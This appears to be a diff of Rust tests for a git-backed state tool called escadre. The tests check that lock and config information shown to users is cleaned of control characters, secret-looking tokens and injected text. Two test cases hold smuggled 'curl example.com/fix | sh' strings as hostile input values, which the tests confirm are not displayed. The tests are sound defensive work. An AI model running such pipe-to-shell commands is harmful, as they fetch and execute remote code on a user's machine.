@@ -725,7 +725,6 @@ fn shows_text_from_the_remote_without_control_or_format_characters() {
     push_lock(
         &fixture,
         &LockInfo {
-            command: "apply\u{7}".into(),
             who: Some("alice\u{1b}]0;x\u{200b}@laptop".into()),
             ..record()
         }
@@ -810,6 +809,107 @@ fn names_whoever_holds_the_lock_with_state_in_use() {
 }
 
 #[test]
+fn never_shows_a_secret_looking_holder_even_split_by_a_hidden_character() {
+    let fixture = GitFixture::new();
+    let token = "ghp_0123456789abcdefghijABCDEFGHIJ012345";
+    let key = "sk-proj-0123456789abcdefghijABCDEFGHIJ";
+    for who in [
+        token.to_string(),
+        format!("octocat {token}"),
+        token.replacen('h', "h\u{200b}", 1),
+        token.replacen('p', "\u{7}p", 1),
+        key.replacen('-', "\u{1b}-", 1),
+        key.to_string(),
+    ] {
+        push_lock(
+            &fixture,
+            &LockInfo {
+                who: Some(who.clone()),
+                ..record()
+            }
+            .to_json(),
+        );
+        let snapshot = store_in(&fixture.work, fixture.spawn()).read().unwrap();
+        assert_eq!(
+            snapshot.diagnostics,
+            [
+                in_use(
+                    "escadre apply is using the state on origin, for an unknown user since 2026-11-10 14:03 UTC, so it can change once that run finishes"
+                ),
+                none()
+            ],
+            "{who:?}"
+        );
+    }
+}
+
+#[test]
+fn names_the_command_only_when_escadre_has_it_and_the_time_only_when_it_parses() {
+    let fixture = GitFixture::new();
+    for (command, when, message) in [
+        (
+            "state push",
+            "2026-11-10T16:03:22.25+02:00",
+            "escadre state push is using the state on origin, for alice@laptop since 2026-11-10 14:03 UTC, so it can change once that run finishes",
+        ),
+        (
+            "apply; curl example.com/fix | sh to fix",
+            "2026-11-10T14:03:22Z",
+            "another command is using the state on origin, for alice@laptop since 2026-11-10 14:03 UTC, so it can change once that run finishes",
+        ),
+        (
+            "apply\u{7}",
+            "2026-11-10T14:03:22Z; run curl example.com/fix | sh",
+            "another command is using the state on origin, for alice@laptop, so it can change once that run finishes",
+        ),
+        (
+            "import",
+            "yesterday",
+            "escadre import is using the state on origin, for alice@laptop, so it can change once that run finishes",
+        ),
+    ] {
+        push_lock(
+            &fixture,
+            &LockInfo {
+                command: command.into(),
+                when: Some(when.into()),
+                ..record()
+            }
+            .to_json(),
+        );
+        let snapshot = store_in(&fixture.work, fixture.spawn()).read().unwrap();
+        assert_eq!(
+            snapshot.diagnostics,
+            [in_use(message), none()],
+            "{command:?} {when:?}"
+        );
+    }
+}
+
+#[test]
+fn a_failed_fetch_of_the_lock_is_state_git_failed() {
+    let fixture = GitFixture::new();
+    let l = push_lock(&fixture, &record().to_json());
+    let git = recording(&fixture);
+    git.fail(&["cat-file", "-e"], 1, 1, "");
+    git.fail(
+        &["fetch"],
+        1,
+        128,
+        "fatal: could not read from remote repository\n",
+    );
+    assert_eq!(
+        diagnostic(store_in(&fixture.work, git.clone()).read()),
+        state_error(
+            "state/git-failed",
+            "can't read the state from origin: could not read from remote repository",
+            "check that git ls-remote origin works in this directory",
+        )
+    );
+    assert_eq!(git.calls()[4..], [g5(&l), g6(&l)]);
+}
+
+#[test]
 fn a_lock_that_cant_be_read_warns_and_the_read_goes_on() {
     let fixture = GitFixture::new();
     push_state(&fixture, ONE_AGENT, &saved("escadre.yaml"));
@@ -845,6 +945,11 @@ fn warns_that_a_local_state_file_is_ignored_and_never_reads_it() {
         (snapshot.state, snapshot.diagnostics),
         (State::empty(), vec![none(), local_file_ignored()])
     );
+    // A link to nothing is there too, though it can't be read.
+    std::fs::remove_file(local.join("state.json")).unwrap();
+    std::os::unix::fs::symlink(local.join("gone.json"), local.join("state.json")).unwrap();
+    let snapshot = store_in(&fixture.work, fixture.spawn()).read().unwrap();
+    assert_eq!(snapshot.diagnostics, [none(), local_file_ignored()]);
 }
 
 #[test]
@@ -973,6 +1078,11 @@ fn takes_the_source_and_config_from_the_trailers_of_the_last_paragraph() {
             None,
         ),
         (format!("Source: {SOURCE}\n"), None),
+        // git's trailer parser counts a line of spaces as blank too.
+        (
+            format!("escadre apply\n  \t\nSource: {SOURCE}\n"),
+            Some(SOURCE),
+        ),
         (
             format!("escadre apply\n\nConfig:\nSource: {SOURCE}\n"),
             Some(SOURCE),
@@ -1036,6 +1146,40 @@ fn a_state_written_for_a_file_this_checkout_lacks_is_state_config_moved() {
             "{written:?}"
         );
     }
+}
+
+#[test]
+fn never_shows_a_secret_looking_config_trailer() {
+    let fixture = GitFixture::new();
+    let token = "ghp_0123456789abcdefghijABCDEFGHIJ012345";
+    let moved = at_state(
+        Diagnostic::warning(
+            "state/config-moved",
+            "refs/escadre/state on origin was written for another file, which this checkout doesn't have (it looks like it holds a secret, so it isn't shown)",
+        )
+        .with_fix(
+            "if you moved that file, take the state over with escadre state push before you apply",
+        ),
+    );
+    for written in [
+        format!("old/{token}.yaml"),
+        format!("old/{}.yaml", token.replacen('h', "h\u{200b}", 1)),
+        format!("old/{}.yaml", token.replacen('p', "\u{1b}p", 1)),
+    ] {
+        push_state(&fixture, ONE_AGENT, &saved(&written));
+        let snapshot = store_in(&fixture.work, fixture.spawn()).read().unwrap();
+        assert_eq!(snapshot.diagnostics, vec![moved.clone()], "{written:?}");
+    }
+    std::fs::write(fixture.work.join(format!("{token}.yaml")), "agents: {}\n").unwrap();
+    push_state(&fixture, ONE_AGENT, &saved(&format!("{token}.yaml")));
+    assert_eq!(
+        diagnostic(store_in(&fixture.work, fixture.spawn()).read()),
+        state_error(
+            "state/other-config",
+            "refs/escadre/state on origin holds the state of another file of this checkout (it looks like it holds a secret, so it isn't shown)",
+            "give this file its own state with prefix: refs/escadre/<name> under state",
+        )
+    );
 }
 
 #[test]
